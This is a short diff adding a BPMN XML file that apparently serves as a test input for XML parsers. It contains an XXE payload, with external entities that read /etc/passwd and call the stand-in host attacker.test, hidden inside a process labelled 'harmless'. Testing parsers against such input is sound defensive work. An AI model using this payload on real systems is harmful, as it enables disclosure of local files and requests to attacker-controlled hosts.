@@ -1,0 +1,8 @@
+<?xml version="1.0"?>
+<!DOCTYPE definitions [
+  <!ENTITY secret SYSTEM "file:///etc/passwd">
+  <!ENTITY remote SYSTEM "http://attacker.test/collect">
+]>
+<definitions xmlns="http://www.omg.org/spec/BPMN/20100524/MODEL">
+  <process id="harmless" name="&secret;"><task id="t" name="&remote;" /></process>
+</definitions>
